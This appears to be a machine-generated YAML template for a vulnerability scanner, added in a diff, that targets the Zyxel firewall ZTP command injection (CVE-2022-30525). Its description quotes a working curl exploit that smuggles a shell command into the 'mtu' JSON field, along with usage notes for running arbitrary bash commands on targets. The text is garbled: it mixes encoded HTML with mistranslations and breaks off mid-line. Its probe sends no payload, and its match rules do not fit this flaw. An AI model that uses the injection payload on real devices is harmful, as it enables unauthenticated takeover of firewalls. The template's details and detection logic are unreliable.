@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-5408'
+Name: 'cve-2022-30525-Zyxel firewalls ztp 远程命令执行漏洞（CVE-2022-30525）'
+CVEId: 'cve-2022-30525'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/ztp/cgi-bin/handler'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-30525-Zyxel firewalls ztp 远程命令执行漏洞（CVE-2022-30525）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-30525作者：1 vere $k%3Cbr%3E
+  ** Rapid 7 ** 发现并报告了一个影响支持零接触预配置（ZTP）的合勤防火墙的漏洞，其中包括ATP系列、VPN系列和MSG FLEX系列（包括USG 20-VPN和USG 20 W-VPN）。该漏洞标识为UTE-2022-30525，允许未经身份验证的远程攻击者以受影响设备上的无人用户身份实现任意代码执行。%3C/p%3E
+  %3Cp%3E下表包含受影响的型号和硬件版本。%3C/p%3E
+  %3Cp%3E受影响的型号%3Cbr%3E
+  MSG FLEX 100、100 W、200、500、700 ZLD 5.00至ZLD 5.21补丁1%3Cbr%3E
+  USG 20-VPN、USG 20 W-VPN ZLD5.10至ZLD5.21补丁1%3Cbr%3E
+  ATP 100， 200， 500， 700， 800 ZLD5.10 到 ZLD5.21 修补程序 1%3Cbr%3E
+  VPN系列也支持ZTP，因此不会受到攻击，因为它不支持所需的功能。%3C/p%3E
+  %3Cp%3E受影响的模型很容易受到未经身份验证的远程命令通过管理HTTP接口注入的攻击。命令以“nobody”用户的身份执行。此漏洞通过'/ztp/cgi-bin/handler ' URI被利用。%3C/p%3E
+  %3Cp%3E##卷曲示例%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -v --insecure -X POST -H "Content-Type: application/json" -d
+  '{"command":"setWanPortSt","proto":"dhcp","port":"4","vlan_tagged"
+  :"1","vlanid":"5","mtu":"; ping 192.168.1.220;","data":"hi"}'
+  https://192.168.1.1/ztp/cgi-bin/handler
+  %3C/pre%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cp%3E应该创建一个“cmds”文件，您可以在其中添加要通过程序以下一种格式执行的命令：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ebash -c "command#1 && command#2 && etc."
+  For example:
+  bash -c "ping 8.8.8.8"
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3E戈朗%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E1. g
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9150）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109150
+  https://github.com/iveresk/cve-2022-30525
+  https://github.com/iveresk/cve-2022-30525.git
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-30525-Zyxel firewalls ztp 远程命令执行漏洞（CVE-2022-30525）
+    Description: |
+      【语料描述】cve-2022-30525-Zyxel firewalls ztp 远程命令执行漏洞（CVE-2022-30525）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-30525作者：1 vere $k%3Cbr%3E
+      ** Rapid 7 ** 发现并报告了一个影响支持零接触预配置（ZTP）的合勤防火墙的漏洞，其中包括ATP系列、VPN系列和MSG FLEX系列（包括USG 20-VPN和USG 20 W-VPN）。该漏洞标识为UTE-2022-30525，允许未经身份验证的远程攻击者以受影响设备上的无人用户身份实现任意代码执行。%3C/p%3E
+      %3Cp%3E下表包含受影响的型号和硬件版本。%3C/p%3E
+      %3Cp%3E受影响的型号%3Cbr%3E
+      MSG FLEX 100、100 W、200、500、700 ZLD 5.00至ZLD 5.21补丁1%3Cbr%3E
+      USG 20-VPN、USG 20 W-VPN ZLD5.10至ZLD5.21补丁1%3Cbr%3E
+      ATP 100， 200， 500， 700， 800 ZLD5.10 到 ZLD5.21 修补程序 1%3Cbr%3E
+      VPN系列也支持ZTP，因此不会受到攻击，因为它不支持所需的功能。%3C/p%3E
+      %3Cp%3E受影响的模型很容易受到未经身份验证的远程命令通过管理HTTP接口注入的攻击。命令以“nobody”用户的身份执行。此漏洞通过'/ztp/cgi-bin/handler ' URI被利用。%3C/p%3E
+      %3Cp%3E##卷曲示例%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -v --insecure -X POST -H "Content-Type: application/json" -d
+      '{"command":"setWanPortSt","proto":"dhcp","port":"4","vlan_tagged"
+      :"1","vlanid":"5","mtu":"; ping 192.168.1.220;","data":"hi"}'
+      https://192.168.1.1/ztp/cgi-bin/handler
+      %3C/pre%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cp%3E应该创建一个“cmds”文件，您可以在其中添加要通过程序以下一种格式执行的命令：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ebash -c "command#1 && command#2 && etc."
+      For example:
+      bash -c "ping 8.8.8.8"
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3E戈朗%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E1. g
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9150）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9150)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9150). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
